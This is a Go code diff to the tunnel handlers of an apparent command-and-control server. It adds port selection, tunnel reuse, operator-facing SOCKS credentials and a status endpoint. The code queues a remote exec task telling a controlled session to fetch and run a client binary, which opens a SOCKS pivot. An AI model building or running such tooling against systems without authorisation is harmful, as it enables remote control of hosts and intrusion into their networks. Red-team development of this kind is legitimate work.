@@ -5,6 +5,7 @@ import (
 	"encoding/json"
 	"errors"
 	"fmt"
+	"io"
 	"net/http"
 	"strings"
 	"time"
@@ -756,7 +757,22 @@ func (s *Server) c2TunnelStart(w http.ResponseWriter, r *http.Request) {
 		c2Error(w, err)
 		return
 	}
-	inst, err := s.m.Tunnels().StartTunnel(sess.ID)
+	// optional {"port": 1080…1089}; 0/absent = auto-pick first free
+	var body struct {
+		Port int `json:"port"`
+	}
+	if r.Body != nil {
+		_ = json.NewDecoder(io.LimitReader(r.Body, 512)).Decode(&body)
+	}
+	tm := s.m.Tunnels()
+	prev := tm.Instance(sess.ID)
+	if body.Port != 0 && prev != nil && prev.SocksPort != body.Port {
+		// explicit port change: tear the old instance down (a fresh token and
+		// bootstrap follow below)
+		_ = tm.StopTunnel(sess.ID)
+		prev = nil
+	}
+	inst, err := tm.StartTunnel(sess.ID, body.Port)
 	if err != nil {
 		writeErr(w, 409, err.Error())
 		return
@@ -783,24 +799,48 @@ func (s *Server) c2TunnelStart(w http.ResponseWriter, r *http.Request) {
 		}
 		base = fmt.Sprintf("%s://%s", scheme, r.Host)
 	}
-	// push the bootstrap command through the task channel: fetch the client
-	// binary (token-gated), run it against the WS endpoint.
 	cmd := c2.BootstrapTunnelCommand(base, inst.Token, sess.OS, sess.Arch)
-	if _, err := m.EnqueueTask(c2.EnqueueTaskInput{
-		SessionID: sess.ID,
-		TaskType:  c2.TaskTypeExec,
-		Payload:   map[string]interface{}{"command": cmd, "timeout_seconds": float64(180)},
-		Source:    "manual",
-	}); err != nil {
-		_ = s.m.Tunnels().StopTunnel(sess.ID)
-		c2Error(w, err)
+	if prev == nil { // only a freshly created instance needs its client pushed
+		if _, err := m.EnqueueTask(c2.EnqueueTaskInput{
+			SessionID: sess.ID,
+			TaskType:  c2.TaskTypeExec,
+			Payload:   map[string]interface{}{"command": cmd, "timeout_seconds": float64(180)},
+			Source:    "manual",
+		}); err != nil {
+			_ = tm.StopTunnel(sess.ID)
+			c2Error(w, err)
+			return
+		}
+	}
+	writeJSON(w, 200, s.tunnelInfo(inst))
+}
+
+// tunnelInfo renders the operator-facing tunnel descriptor: SOCKS address,
+// RFC1929 credentials, client attach state.
+func (s *Server) tunnelInfo(inst *c2.TunnelInstance) map[string]any {
+	host := c2.DetectExternalIP()
+	if host == "" {
+		host = "127.0.0.1"
+	}
+	return map[string]any{
+		"port":        inst.SocksPort,
+		"public_host": host,
+		"username":    c2.SocksAuthUsername,
+		"password":    inst.Token,
+		"socks_addr":  fmt.Sprintf("%s:%d", host, inst.SocksPort),
+		"token":       inst.Token,
+		"attached":    inst.Attached(),
+	}
+}
+
+// c2TunnelStatus reports the live tunnel for a session (404 when none) so the
+// UI can restore state across reloads — tunnels outlive page views.
+func (s *Server) c2TunnelStatus(w http.ResponseWriter, r *http.Request) {
+	if inst := s.m.Tunnels().Instance(r.PathValue("id")); inst != nil {
+		writeJSON(w, 200, s.tunnelInfo(inst))
 		return
 	}
-	writeJSON(w, 200, map[string]any{
-		"socks_addr": fmt.Sprintf("127.0.0.1:%d", inst.SocksPort),
-		"token":      inst.Token,
-		"bootstrap":  cmd,
-	})
+	writeErr(w, 404, "no tunnel for this session")
 }
 
 func (s *Server) c2TunnelStop(w http.ResponseWriter, r *http.Request) {
